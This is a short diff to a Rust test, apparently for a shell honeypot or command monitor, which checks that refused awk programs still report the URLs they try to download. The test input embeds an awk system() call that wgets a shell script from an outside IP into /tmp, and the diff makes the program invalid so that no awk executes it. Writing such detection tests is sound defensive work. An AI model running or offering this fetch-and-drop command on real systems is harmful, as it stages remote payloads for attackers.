@@ -638,7 +638,8 @@ async fn refused_awk_programs_report_their_downloads() {
     let mut s = session(h, line_mode());
     script(
         &mut s,
-        "awk 'BEGIN { system(\"wget http://203.0.113.9/a.sh -O /tmp/a\") }'",
+        // A function defined twice: no awk runs this program.
+        "awk 'function f() {} function f() {} BEGIN { system(\"wget http://203.0.113.9/a.sh -O /tmp/a\") }'",
     )
     .await;
     let urls: Vec<_> = obs
